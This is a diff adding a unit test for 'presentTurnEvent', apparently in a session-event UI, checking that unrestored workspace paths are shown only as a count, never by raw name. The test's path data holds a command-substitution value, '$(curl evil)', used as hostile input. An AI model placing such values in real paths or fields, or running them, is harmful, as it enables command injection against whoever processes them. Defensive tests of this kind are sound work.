@@ -516,6 +516,27 @@ describe("presentTurnEvent", () => {
         },
       ],
     });
+    // No name may be shown: one line with only the count, not the raw key.
+    expect(
+      presentTurnEvent({
+        event: "system",
+        data: {
+          type: "system",
+          subtype: "workspace_paths_not_restored",
+          restored_revision: 2,
+          paths: ["$(curl evil)"],
+          count: 2,
+        },
+      }),
+    ).toEqual({
+      label: { key: "session.event.kind.system" },
+      summary: [
+        {
+          key: "session.event.workspacePathsNotRestoredUnnamed",
+          params: { count: "2" },
+        },
+      ],
+    });
     // An engine's own system event of that name, carrying no list, is not it.
     expect(
       presentTurnEvent({
